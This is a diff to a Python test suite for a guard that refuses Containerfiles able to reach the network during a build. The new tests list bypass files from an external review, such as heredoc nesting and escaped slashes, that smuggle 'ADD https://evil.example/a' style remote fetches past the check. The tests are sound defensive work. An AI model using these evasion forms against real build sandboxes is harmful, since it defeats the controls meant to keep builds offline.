@@ -531,9 +531,60 @@ class TheGuardAdmitsNoNetworkButNone(guard_tests.Base):
         self.assertTrue(box.containerfile_problem(body.replace("SCRIPT\nLABEL", "SCRIPT \nADD https://evil.example/a /a\nLABEL").encode()), 'an instruction after a lenient terminator')
         self.assertTrue(box.containerfile_problem(body.replace("SCRIPT\nLABEL", "SCRIPT\nADD https://evil.example/a /a\nLABEL").encode()))
         self.assertTrue(box.containerfile_problem(body.replace("'SCRIPT'", '"SCRIPT"').encode()), 'only the single-quoted form is a heredoc here')
-        self.assertTrue(box.containerfile_problem(("FROM scratch\nRUN <<'SCRIPT'\nset -eu\nprintf a \\\n b\n").encode()) is None, 'an unterminated body is the builder\'s error, not a hole')
+        self.assertIn('ends inside a heredoc', box.containerfile_problem(("FROM scratch\nRUN <<'SCRIPT'\nset -eu\nprintf a \\\n b\n").encode()))
         # the same text is judged line by line when it is not a RUN heredoc
         self.assertTrue(box.containerfile_problem(body.replace('RUN <<', 'COPY <<').encode()))
+
+    def test_the_bypass_files_of_the_second_external_review_are_refused(self):
+        """External review S-P3-3 (a) and (b): the builder gives COPY and ADD heredocs too, ends a body only at the exact tag, and decodes JSON escapes before it fetches. Each of these was admitted before."""
+        files = {
+            'COPY heredoc hiding a RUN heredoc': "FROM scratch\nCOPY <<EOF /x\nRUN <<'X'\nEOF\nADD https://example.invalid/a /a\n",
+            'ADD heredoc hiding a RUN heredoc': "FROM scratch\nADD <<EOF /x\nRUN <<'X'\nEOF\nADD https://example.invalid/a /a\n",
+            'the same ending in a label': "FROM scratch\nCOPY <<EOF /x\nRUN <<'X'\nEOF\nLABEL probe=reached\n",
+            'a body line that is the tag with a space': "FROM scratch\nRUN <<'EOF'\n EOF\nRUN <<'X'\nEOF\nADD https://example.invalid/a /a\n",
+            'a body line that is the tag with a space and no end': "FROM scratch\nRUN <<'EOF'\n EOF\nRUN <<'X'\nADD https://example.invalid/a /a\n",
+            'a body line that is the tag with a tab': "FROM scratch\nRUN <<'EOF'\n\tEOF\nRUN <<'X'\nEOF\nADD https://example.invalid/a /a\n",
+            'ADD with JSON-escaped slashes': 'FROM scratch\nADD ["https:\\/\\/example.invalid\\/a", "\\/a"]\n',
+            'ADD with unicode-escaped slashes': 'FROM scratch\nADD ["https:\\u002f\\u002fexample.invalid\\u002fa", "/a"]\n',
+            'ADD with an escaped git address': 'FROM scratch\nADD ["git\\u0040github.com:org\\/repo", "/a"]\n',
+            'ADD with an escaped .git': 'FROM scratch\nADD ["repo\\u002egit", "/a"]\n',
+            'ADD with a plain JSON form': 'FROM scratch\nADD ["https://example.invalid/a", "/a"]\n',
+            'ADD with a local JSON form': 'FROM scratch\nADD ["a", "/a"]\n',
+            'ADD with an option and a JSON form': 'FROM scratch\nADD --chown=0:0 ["a", "/a"]\n',
+            'COPY with escaped slashes': 'FROM scratch\nCOPY ["https:\\/\\/example.invalid\\/a", "\\/a"]\n',
+            'COPY with a JSON form': 'FROM scratch\nCOPY ["a", "/a"]\n',
+            'ADD with a backslash': 'FROM scratch\nADD a\\b /a\n',
+            'ONBUILD ADD with escapes': 'FROM scratch\nONBUILD ADD ["https:\\/\\/example.invalid\\/a", "/a"]\n',
+        }
+        for label, text in files.items():
+            with self.subTest(label):
+                self.assertTrue(box.containerfile_problem(text.encode()), label)
+                self.assertRefused(self.containerfile_build(text), 'Containerfile')
+
+    def test_a_heredoc_is_only_the_one_exact_run_form_and_ends_only_at_its_exact_tag(self):
+        good = "FROM scratch\nRUN <<'SCRIPT'\nset -eu\n  SCRIPT\nSCRIPT\nLABEL a=b\n"
+        self.assertIsNone(box.containerfile_problem(good.encode()), 'a stripped match is not the end: the body goes on to the exact line')
+        self.assertIsNone(box.containerfile_problem(good.replace('\n', '\r\n').encode()), 'CRLF line ends are the same lines')
+        for label, text in {'COPY heredoc': 'FROM scratch\nCOPY <<EOF /x\nEOF\n', 'ADD heredoc': 'FROM scratch\nADD <<EOF /x\nEOF\n', 'COPY quoted': "FROM scratch\nCOPY <<'EOF' /x\nEOF\n",
+                            'COPY dash': 'FROM scratch\nCOPY <<-EOF /x\nEOF\n', 'RUN unquoted': 'FROM scratch\nRUN <<EOF\ntrue\nEOF\n', 'RUN double quoted': 'FROM scratch\nRUN <<"EOF"\ntrue\nEOF\n',
+                            'RUN dash': "FROM scratch\nRUN <<-'EOF'\ntrue\nEOF\n", 'RUN with a command after': "FROM scratch\nRUN <<'EOF' cat\ntrue\nEOF\n",
+                            'a heredoc in a label': 'FROM scratch\nLABEL a=<<b\n', 'a heredoc in an echo': 'FROM scratch\nRUN echo <<x\n', 'a heredoc after ONBUILD': "FROM scratch\nONBUILD RUN <<'EOF'\ntrue\nEOF\n",
+                            'the end of the file inside a body': "FROM scratch\nRUN <<'EOF'\ntrue\n", 'the tag with trailing blanks only': "FROM scratch\nRUN <<'EOF'\ntrue\nEOF \n",
+                            'the tag in another case': "FROM scratch\nRUN <<'EOF'\ntrue\neof\n", 'a second heredoc inside a body that never ends': "FROM scratch\nRUN <<'A'\nRUN <<'B'\nA2\nB\n"}.items():
+            with self.subTest(label):
+                self.assertTrue(box.containerfile_problem(text.encode()), label)
+
+    def test_a_stage_number_is_ascii_without_a_leading_zero_and_a_stage_name_is_one_the_builder_allows(self):
+        two = 'FROM scratch AS a\nFROM scratch AS b\n'
+        for number in ('00', '01', '000', '０', '٠', '+0', '-0', '0.0', '²', '0x0', '00000'):
+            with self.subTest(number):
+                self.assertTrue(box.containerfile_problem(f'{two}COPY --from={number} /x /y\n'.encode()), number)
+                self.assertTrue(box.containerfile_problem(f'{two}RUN --mount=type=bind,from={number},target=/x true\n'.encode()), number)
+        self.assertIsNone(box.containerfile_problem(f'{two}COPY --from=0 /x /y\n'.encode()))
+        for name in ('０', 'Aé', '0', '1a', '-a', '_a'):
+            with self.subTest(name):
+                self.assertTrue(box.containerfile_problem(f'FROM scratch AS {name}\nFROM scratch\nCOPY --from={name} /x /y\n'.encode()), name)
+        self.assertIsNone(box.containerfile_problem('FROM scratch AS a.b-c_d1\nFROM scratch\nCOPY --from=a.b-c_d1 /x /y\n'.encode()))
 
     def test_a_numeric_from_is_bounded_by_the_stages_before_it_and_mount_keys_are_read_in_any_case(self):
         two = 'FROM scratch AS a\nFROM scratch AS b\n'
